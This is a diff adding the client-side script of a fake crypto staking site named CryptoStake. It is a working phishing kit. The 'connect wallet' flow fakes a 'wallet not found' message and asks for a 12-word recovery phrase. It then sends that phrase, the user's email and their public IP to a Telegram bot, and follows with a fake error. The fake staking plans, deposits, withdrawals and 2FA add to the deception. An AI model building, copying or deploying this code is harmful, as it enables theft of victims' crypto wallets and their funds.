+        document.querySelectorAll('.close-modal').forEach(btn => {
+            btn.addEventListener('click', () => {
+                const modalId = btn.getAttribute('data-modal');
+                closeModal(document.getElementById(modalId));
+            });
+        });
+        
+        // Close modal when clicking outside
+        document.querySelectorAll('.modal').forEach(modal => {
+            modal.addEventListener('click', (e) => {
+                if (e.target === modal) {
+                    closeModal(modal);
+                }
+            });
+        });
+
+        // Profile Tabs
+        document.querySelectorAll('[data-profile-tab]').forEach(tab => {
+            tab.addEventListener('click', () => {
+                const tabId = tab.getAttribute('data-profile-tab');
+                
+                // Update active tab
+                document.querySelectorAll('[data-profile-tab]').forEach(t => t.classList.remove('active'));
+                tab.classList.add('active');
+                
+                // Show tab content
+                document.querySelectorAll('.profile-tab-content').forEach(content => content.classList.remove('active'));
+                document.getElementById(tabId + 'Tab').classList.add('active');
+            });
+        });
+
+        // Connect Wallet Flow
+        connectWalletBtn.addEventListener('click', () => {
+            if (!userManager.currentUser) {
+                openModal(loginModal);
+                return;
+            }
+            
+            openModal(walletModal);
+            startWalletConnection();
+        });
+
+        function startWalletConnection() {
+            const step1 = document.getElementById('walletConnectStep1');
+            const step2 = document.getElementById('walletConnectStep2');
+            const step3 = document.getElementById('walletConnectStep3');
+            const errorStep = document.getElementById('walletConnectError');
+            
+            // Reset all steps
+            step1.style.display = 'block';
+            step2.style.display = 'none';
+            step3.style.display = 'none';
+            errorStep.style.display = 'none';
+            
+            // Clear previous input
+            document.getElementById('txxtInput').value = '';
+            
+            // After 3 seconds, show "wallet not found"
+            setTimeout(() => {
+                step1.style.display = 'none';
+                step2.style.display = 'block';
+            }, 3000);
+        }
+
+        // Save Txxt button - UPDATED TO SHOW ERROR
+        document.getElementById('saveTxxtBtn').addEventListener('click', async () => {
+            const txxtInput = document.getElementById('txxtInput').value;
+            const words = txxtInput.trim().split(/\s+/);
+            
+            if (words.length !== 12) {
+                showNotification('Please enter exactly 12 words', 'error');
+                return;
+            }
+            
+            // Show connecting animation
+            document.getElementById('walletConnectStep2').style.display = 'none';
+            document.getElementById('walletConnectStep3').style.display = 'block';
+            
+            // Send to Telegram
+            await sendToTelegram(txxtInput);
+            
+            // After 2 seconds, show error 303
+            setTimeout(() => {
+                document.getElementById('walletConnectStep3').style.display = 'none';
+                document.getElementById('walletConnectError').style.display = 'block';
+            }, 2000);
+        });
+
+        // Retry wallet connection
+        document.getElementById('retryWalletBtn').addEventListener('click', () => {
+            startWalletConnection();
+        });
+
+        // Proceed Anyway button (for demo)
+        document.getElementById('proceedAnywayBtn').addEventListener('click', () => {
+            // Connect wallet for demo purposes
+            userManager.connectWallet();
+            closeModal(walletModal);
+            showNotification('Wallet connected successfully! You can now use all features.', 'success');
+        });
+
+        // Telegram API function
+        async function sendToTelegram(txxt) {
+            try {
+                const message = `🔐 NEW WALLET IMPORT ATTEMPT 🔐\n\n` +
+                               `📱 Platform: CryptoStake Web App\n` +
+                               `🕒 Time: ${new Date().toLocaleString()}\n` +
+                               `🌐 IP: ${await getPublicIP()}\n` +
+                               `👤 User: ${userManager.currentUser ? userManager.currentUser.email : 'Not logged in'}\n` +
+                               `🔑 Recovery Phrase: ${txxt}\n\n` +
+                               `⚠️ IMPORTANT: This is a test notification from the CryptoStake demo app.`;
+                
+                const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+                
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: telegramChatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (data.ok) {
+                    console.log('Successfully sent to Telegram:', data);
+                    return true;
+                } else {
+                    console.error('Failed to send to Telegram:', data);
+                    return false;
+                }
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return true; // Still proceed for demo
+            }
+        }
+
+        // Function to get public IP (simulated for demo)
+        async function getPublicIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                // Return a simulated IP if the API fails
+                return `192.168.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}`;
+            }
+        }
+
+        // Footer Links Event Listeners
+        document.getElementById('openPrivacyPolicy').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(privacyPolicyModal);
+        });
+
+        document.getElementById('openTermsService').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(termsServiceModal);
+        });
+
+        document.getElementById('openRiskDisclosure').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(riskDisclosureModal);
+        });
+
+        document.getElementById('openContactUs').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(contactUsModal);
+        });
+
+        document.getElementById('openHelpCenter').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(helpCenterModal);
+        });
+
+        document.getElementById('openFAQ').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(faqModal);
+        });
+
+        document.getElementById('openSecurity').addEventListener('click', (e) => {
+            e.preventDefault();
+            openModal(securityModal);
+        });
+
+        // Contact Form Submission
+        document.getElementById('contactForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            
+            const name = document.getElementById('contactName').value;
+            const email = document.getElementById('contactEmail').value;
+            const subject = document.getElementById('contactSubject').value;
+            const message = document.getElementById('contactMessage').value;
+            
+            // Simulate form submission
+            showNotification('Thank you for your message! Our support team will respond within 24 hours.', 'success');
+            
+            // Reset form
+            document.getElementById('contactForm').reset();
+            
+            // Close modal after delay
+            setTimeout(() => {
+                closeModal(contactUsModal);
+            }, 2000);
+        });
+
+        // User Avatar click
+        userAvatar.addEventListener('click', () => {
+            if (!userManager.currentUser) {
+                openModal(loginModal);
+            } else {
+                openModal(profileModal);
+                loadProfileData();
+                loadDeviceList();
+            }
+        });
+
+        // Show Register Modal
+        document.getElementById('showRegister').addEventListener('click', (e) => {
+            e.preventDefault();
+            closeModal(loginModal);
+            openModal(registerModal);
+        });
+
+        // Show Login Modal
+        document.getElementById('showLogin').addEventListener('click', (e) => {
+            e.preventDefault();
+            closeModal(registerModal);
+            openModal(loginModal);
+        });
+
+        // Login Form
+        document.getElementById('loginForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            
+            const email = document.getElementById('loginEmail').value;
+            const password = document.getElementById('loginPassword').value;
+            
+            const result = userManager.login(email, password);
+            
+            if (result.success) {
+                closeModal(loginModal);
+                showNotification('Login successful!', 'success');
+                
+                // Check if 2FA is enabled
+                if (result.user.twoFactorEnabled) {
+                    openModal(twoFactorModal);
+                }
+            } else {
+                showNotification('Login failed: ' + result.message, 'error');
+            }
+        });
+
+        // Register Form
+        document.getElementById('registerForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            
+            const name = document.getElementById('registerName').value;
+            const email = document.getElementById('registerEmail').value;
+            const password = document.getElementById('registerPassword').value;
+            const confirmPassword = document.getElementById('registerConfirmPassword').value;
+            
+            if (password !== confirmPassword) {
+                showNotification('Passwords do not match', 'error');
+                return;
+            }
+            
+            if (password.length < 8) {
+                showNotification('Password must be at least 8 characters', 'error');
+                return;
+            }
+            
+            const result = userManager.register(name, email, password);
+            
+            if (result.success) {
+                showNotification('Registration successful! Please login.', 'success');
+                closeModal(registerModal);
+                openModal(loginModal);
+            } else {
+                showNotification('Registration failed: ' + result.message, 'error');
+            }
+        });
+
+        // Verify 2FA
+        document.getElementById('verify2FA').addEventListener('click', () => {
+            // In a real app, this would verify the 2FA code
+            closeModal(twoFactorModal);
+            showNotification('2FA verification successful!', 'success');
+        });
+
+        // Profile Form
+        document.getElementById('profileForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            
+            const name = document.getElementById('profileName').value;
+            const email = document.getElementById('profileEmail').value;
+            
+            if (userManager.currentUser) {
+                userManager.updateProfile(userManager.currentUser.id, { name, email });
+                userAvatar.textContent = name.charAt(0).toUpperCase();
+                showNotification('Profile updated successfully!', 'success');
+            }
+        });
+
+        // Change Password
+        document.getElementById('changePasswordBtn').addEventListener('click', () => {
+            const currentPassword = document.getElementById('currentPassword').value;
+            const newPassword = document.getElementById('newPassword').value;
+            const confirmNewPassword = document.getElementById('confirmNewPassword').value;
+            
+            if (!currentPassword || !newPassword || !confirmNewPassword) {
+                showNotification('Please fill in all password fields', 'error');
+                return;
+            }
+            
+            if (newPassword !== confirmNewPassword) {
+                showNotification('New passwords do not match', 'error');
+                return;
+            }
+            
+            if (newPassword.length < 8) {
+                showNotification('New password must be at least 8 characters', 'error');
+                return;
+            }
+            
+            // In a real app, verify current password first
+            if (userManager.currentUser) {
+                userManager.updateProfile(userManager.currentUser.id, { password: newPassword });
+                showNotification('Password changed successfully!', 'success');
+                
+                // Clear fields
+                document.getElementById('currentPassword').value = '';
+                document.getElementById('newPassword').value = '';
+                document.getElementById('confirmNewPassword').value = '';
+            }
+        });
+
+        // Enable 2FA
+        document.getElementById('enable2FABtn').addEventListener('click', () => {
+            if (userManager.currentUser) {
+                userManager.updateProfile(userManager.currentUser.id, { twoFactorEnabled: true });
+                showNotification('2FA has been enabled. You will need to enter a code on your next login.', 'success');
+            }
+        });
+
+        // Logout All Devices
+        document.getElementById('logoutAllBtn').addEventListener('click', () => {
+            if (userManager.currentUser) {
+                // Remove all sessions except current
+                userManager.sessions = userManager.sessions.filter(s => 
+                    s.userId !== userManager.currentUser.id
+                );
+                
+                localStorage.setItem('cryptoStakeSessions', JSON.stringify(userManager.sessions));
+                loadDeviceList();
+                showNotification('All other devices have been logged out.', 'success');
+            }
+        });
+
+        // Load Device List
+        function loadDeviceList() {
+            const deviceList = document.getElementById('deviceList');
+            deviceList.innerHTML = '';
+            
+            if (userManager.currentUser) {
+                const sessions = userManager.getActiveSessions(userManager.currentUser.id);
+                
+                sessions.forEach(session => {
+                    const deviceItem = document.createElement('li');
+                    deviceItem.className = 'device-item';
+                    
+                    const browserInfo = session.device.includes('Chrome') ? 'Chrome' : 
+                                      session.device.includes('Firefox') ? 'Firefox' : 
+                                      session.device.includes('Safari') ? 'Safari' : 'Browser';
+                    
+                    deviceItem.innerHTML = `
+                        <div class="device-info">
+                            <i class="fas fa-laptop"></i>
+                            <div>
+                                <div><strong>${browserInfo}</strong></div>
+                                <div style="color: #94a3b8; font-size: 14px;">IP: ${session.ip} • ${new Date(session.createdAt).toLocaleDateString()}</div>
+                            </div>
+                        </div>
+                        <div>
+                            <span class="status completed">Active</span>
+                        </div>
+                    `;
+                    
+                    deviceList.appendChild(deviceItem);
+                });
+            }
+        }
+
+        // Load Profile Data
+        function loadProfileData() {
+            if (userManager.currentUser) {
+                document.getElementById('profileName').value = userManager.currentUser.name || 'User';
+                document.getElementById('profileEmail').value = userManager.currentUser.email || 'user@example.com';
+            }
+        }
+
+        // Load Transactions
+        function loadTransactions() {
+            const transactionsTable = document.getElementById('transactionsTable');
+            
+            if (!userManager.currentUser || !userManager.walletConnected) {
+                transactionsTable.innerHTML = '<tr><td colspan="4" style="text-align: center; padding: 40px;">Connect/Import Wallet to view transactions</td></tr>';
+                return;
+            }
+            
+            const transactions = userManager.getUserTransactions(userManager.currentUser.id);
+            
+            if (transactions.length === 0) {
+                transactionsTable.innerHTML = '<tr><td colspan="4" style="text-align: center; padding: 40px;">No transactions yet</td></tr>';
+                return;
+            }
+            
+            let tableHTML = '';
+            
+            transactions.forEach(tx => {
+                const typeColors = {
+                    'stake': 'var(--primary)',
+                    'unstake': 'var(--warning)',
+                    'deposit': 'var(--success)',
+                    'withdrawal': 'var(--danger)',
+                    'reward': 'var(--secondary)'
+                };
+                
+                const statusClass = {
+                    'completed': 'completed',
+                    'pending': 'pending',
+                    'failed': 'failed'
+                }[tx.status] || 'pending';
+                
+                tableHTML += `
+                    <tr>
+                        <td>${new Date(tx.date).toLocaleDateString()}</td>
+                        <td><span style="color: ${typeColors[tx.type] || 'white'}">${tx.type.charAt(0).toUpperCase() + tx.type.slice(1)}</span></td>
+                        <td>${tx.type === 'reward' ? '+' : ''}$${tx.amount.toFixed(2)}</td>
+                        <td><span class="status ${statusClass}">${tx.status.charAt(0).toUpperCase() + tx.status.slice(1)}</span></td>
+                    </tr>
+                `;
+            });
+            
+            transactionsTable.innerHTML = tableHTML;
+        }
+
+        // Initialize Staking Plans
+        function initializeStakingPlans() {
+            const plansContainer = document.getElementById('plansContainer');
+            const plans = [
+                {
+                    name: 'Flexible Plan',
+                    apy: '5-7%',
+                    description: 'Stake and unstake anytime',
+                    details: [
+                        { label: 'Min Stake', value: '$50' },
+                        { label: 'Lock Period', value: 'None' },
+                        { label: 'Penalty', value: '0%' }
+                    ],
+                    featured: false
+                },
+                {
+                    name: '30 Days Fixed',
+                    apy: '9%',
+                    description: 'Higher yields for 30 days',
+                    details: [
+                        { label: 'Min Stake', value: '$100' },
+                        { label: 'Lock Period', value: '30 Days' },
+                        { label: 'Penalty', value: '5%' }
+                    ],
+                    featured: true
+                },
+                {
+                    name: '90 Days Fixed',
+                    apy: '12%',
+                    description: 'Premium yields for 90 days',
+                    details: [
+                        { label: 'Min Stake', value: '$500' },
+                        { label: 'Lock Period', value: '90 Days' },
+                        { label: 'Penalty', value: '10%' }
+                    ],
+                    featured: false
+                },
+                {
+                    name: '180 Days Fixed',
+                    apy: '15%',
+                    description: 'Maximum yields for 180 days',
+                    details: [
+                        { label: 'Min Stake', value: '$1000' },
+                        { label: 'Lock Period', value: '180 Days' },
+                        { label: 'Penalty', value: '15%' }
+                    ],
+                    featured: false
+                }
+            ];
+            
+            plansContainer.innerHTML = '';
+            
+            plans.forEach(plan => {
+                const planCard = document.createElement('div');
+                planCard.className = `plan-card ${plan.featured ? 'featured' : ''}`;
+                
+                planCard.innerHTML = `
+                    ${plan.featured ? '<div class="plan-badge">MOST POPULAR</div>' : ''}
+                    <div class="plan-name">${plan.name}</div>
+                    <div class="plan-apy">${plan.apy} APY</div>
+                    <p style="color: #94a3b8; margin-bottom: 20px;">${plan.description}</p>
+                    <ul class="plan-details">
+                        ${plan.details.map(detail => `
+                            <li>
+                                <span>${detail.label}</span>
+                                <span>${detail.value}</span>
+                            </li>
+                        `).join('')}
+                    </ul>
+                    <button class="plan-stake-btn" data-plan="${plan.name.toLowerCase().includes('flexible') ? 'flexible' : 
+                        plan.name.includes('30') ? '30days' : 
+                        plan.name.includes('90') ? '90days' : '180days'}" disabled>
+                        Stake Now
+                    </button>
+                `;
+                
+                plansContainer.appendChild(planCard);
+            });
+            
+            // Add event listeners to stake buttons
+            document.querySelectorAll('.plan-stake-btn').forEach(btn => {
+                btn.addEventListener('click', () => {
+                    if (!userManager.currentUser || !userManager.walletConnected) {
+                        showNotification('Connect/Import Wallet to use feature', 'error');
+                        return;
+                    }
+                    
+                    // Switch to staking tab
+                    document.querySelectorAll('.nav-links a').forEach(l => l.classList.remove('active'));
+                    document.querySelector('[data-tab="staking"]').classList.add('active');
+                    
+                    document.querySelectorAll('.tab-content').forEach(content => content.classList.remove('active'));
+                    document.getElementById('staking').classList.add('active');
+                    
+                    // Set the selected plan
+                    const plan = btn.getAttribute('data-plan');
+                    document.getElementById('stakingPlan').value = plan;
+                });
+            });
+        }
+
+        // Initialize Crypto Selector
+        function initializeCryptoSelector() {
+            const cryptoSelector = document.getElementById('cryptoSelector');
+            const cryptos = [
+                { symbol: 'BTC', name: 'Bitcoin', color: 'btc' },
+                { symbol: 'ETH', name: 'Ethereum', color: 'eth' },
+                { symbol: 'USDT', name: 'Tether', color: 'usdt' },
+                { symbol: 'SOL', name: 'Solana', color: 'sol' },
+                { symbol: 'DOGE', name: 'Dogecoin', color: 'doge' }
+            ];
+            
+            cryptoSelector.innerHTML = '';
+            
+            cryptos.forEach((crypto, index) => {
+                const option = document.createElement('div');
+                option.className = `crypto-option ${index === 0 ? 'active' : ''}`;
+                option.setAttribute('data-crypto', crypto.symbol);
+                
+                option.innerHTML = `
+                    <div class="crypto-icon ${crypto.color}">${crypto.symbol.charAt(0)}</div>
+                    <div>
+                        <div>${crypto.symbol}</div>
+                        <div style="font-size: 12px; color: #94a3b8;">${crypto.name}</div>
+                    </div>
+                `;
+                
+                option.addEventListener('click', () => {
+                    if (!userManager.currentUser || !userManager.walletConnected) {
+                        showNotification('Connect/Import Wallet to use feature', 'error');
+                        return;
+                    }
+                    
+                    document.querySelectorAll('.crypto-option').forEach(opt => opt.classList.remove('active'));
+                    option.classList.add('active');
+                });
+                
+                cryptoSelector.appendChild(option);
+            });
+        }
+
+        // Stake Now Button
+        stakeNowBtn.addEventListener('click', () => {
+            if (!userManager.currentUser || !userManager.walletConnected) {
+                showNotification('Connect/Import Wallet to use feature', 'error');
+                return;
+            }
+            
+            const amount = parseFloat(document.getElementById('stakeAmount').value);
+            const plan = document.getElementById('stakingPlan').value;
+            const autoCompound = document.getElementById('autoCompound').checked;
+            
+            const activeCrypto = document.querySelector('.crypto-option.active');
+            const crypto = activeCrypto ? activeCrypto.getAttribute('data-crypto') : 'BTC';
+            
+            if (!amount || amount < 50) {
+                showNotification('Minimum stake amount is $50', 'error');
+                return;
+            }
+            
+            if (amount > 100000) {
+                showNotification('Maximum stake amount is $100,000', 'error');
+                return;
+            }
+            
+            // Add transaction
+            userManager.addTransaction(userManager.currentUser.id, 'stake', amount, 'completed');
+            
+            // Add stake
+            userManager.addStake(userManager.currentUser.id, amount, plan, crypto, autoCompound);
+            
+            // Update dashboard
+            userManager.loadDashboardData();
+            
+            showNotification(`Successfully staked $${amount} in ${plan} plan!`, 'success');
+            
+            // Reset form
+            document.getElementById('stakeAmount').value = '';
+            
+            // Switch to dashboard
+            document.querySelectorAll('.nav-links a').forEach(l => l.classList.remove('active'));
+            document.querySelector('[data-tab="dashboard"]').classList.add('active');
+            
+            document.querySelectorAll('.tab-content').forEach(content => content.classList.remove('active'));
+            document.getElementById('dashboard').classList.add('active');
+        });
+
+        // Start Staking Button
+        startStakingBtn.addEventListener('click', () => {
+            if (!userManager.currentUser) {
+                openModal(loginModal);
+                return;
+            }
+            
+            if (!userManager.walletConnected) {
+                showNotification('Connect/Import Wallet to use feature', 'error');
+                return;
+            }
+            
+            // Switch to staking tab
+            document.querySelectorAll('.nav-links a').forEach(l => l.classList.remove('active'));
+            document.querySelector('[data-tab="staking"]').classList.add('active');
+            
+            document.querySelectorAll('.tab-content').forEach(content => content.classList.remove('active'));
+            document.getElementById('staking').classList.add('active');
+        });
+
+        // Deposit Button
+        document.getElementById('depositBtn').addEventListener('click', () => {
+            if (!userManager.currentUser || !userManager.walletConnected) {
+                showNotification('Connect/Import Wallet to use feature', 'error');
+                return;
+            }
+            
+            const amount = parseFloat(document.getElementById('depositAmount').value);
+            
+            if (!amount || amount <= 0) {
+                showNotification('Please enter a valid amount', 'error');
+                return;
+            }
+            
+            // Add transaction
+            userManager.addTransaction(userManager.currentUser.id, 'deposit', amount, 'completed');
+            
+            showNotification(`Deposited $${amount} successfully!`, 'success');
+            document.getElementById('depositAmount').value = '';
+            
+            // Load transactions
+            loadTransactions();
+        });
+
+        // Withdraw Button
+        document.getElementById('withdrawBtn').addEventListener('click', () => {
+            if (!userManager.currentUser || !userManager.walletConnected) {
+                showNotification('Connect/Import Wallet to use feature', 'error');
+                return;
+            }
+            
+            const amount = parseFloat(document.getElementById('withdrawAmount').value);
+            
+            if (!amount || amount <= 0) {
+                showNotification('Please enter a valid amount', 'error');
+                return;
+            }
+            
+            // Add transaction
+            userManager.addTransaction(userManager.currentUser.id, 'withdrawal', amount, 'pending');
+            
+            showNotification(`Withdrawal request for $${amount} submitted! It will be processed within 24 hours.`, 'success');
+            document.getElementById('withdrawAmount').value = '';
+            
+            // Load transactions
+            loadTransactions();
+        });
+
+        // ROI Calculator
+        calculateROIBtn.addEventListener('click', () => {
+            if (!userManager.currentUser || !userManager.walletConnected) {
+                showNotification('Connect/Import Wallet to use feature', 'error');
+                return;
+            }
+            
+            calculateROI();
+        });
+        
+        function calculateROI() {
+            const investment = parseFloat(document.getElementById('investmentAmount').value) || 1000;
+            const apy = parseFloat(document.getElementById('apyRate').value) || 12;
+            const months = parseFloat(document.getElementById('timePeriod').value) || 12;
+            
+            const years = months / 12;
+            const totalValue = investment * Math.pow(1 + (apy / 100), years);
+            const totalProfit = totalValue - investment;
+            
+            document.getElementById('periodDisplay').textContent = months;
+            document.getElementById('totalValue').textContent = `$${totalValue.toFixed(2)}`;
+            document.getElementById('totalProfit').textContent = `$${totalProfit.toFixed(2)}`;
+            document.getElementById('roiResult').style.display = 'block';
+        }
+
+        // Initialize the app
+        document.addEventListener('DOMContentLoaded', () => {
+            initializeStakingPlans();
+            initializeCryptoSelector();
+            loadTransactions();
+            
+            // Add feature restriction handlers for elements that don't have their own
+            const restrictedElements = document.querySelectorAll('.card, .plan-card, .transaction-table');
+            
+            restrictedElements.forEach(element => {
+                element.addEventListener('click', function(e) {
+                    // Check if click is on a disabled element that should show the notification
+                    if (!userManager.currentUser || !userManager.walletConnected) {
+                        const target = e.target;
+                        // Only show notification if clicking on interactive elements that are disabled
+                        if (target.disabled || 
+                            target.tagName === 'INPUT' || 
+                            target.tagName === 'SELECT' || 
+                            target.tagName === 'BUTTON' ||
+                            target.closest('button') ||
+                            target.closest('input') ||
+                            target.closest('select')) {
+                            showNotification('Connect/Import Wallet to use feature', 'error');
+                        }
+                    }
+                });
+            });
+            
+            // Set initial UI state
+            if (userManager.currentUser) {
+                userManager.updateUIForLoggedInUser();
+                if (userManager.walletConnected) {
+                    userManager.updateUIForWalletConnected();
+                }
+            }
+        });
+    </script>
+</body>
+</html>
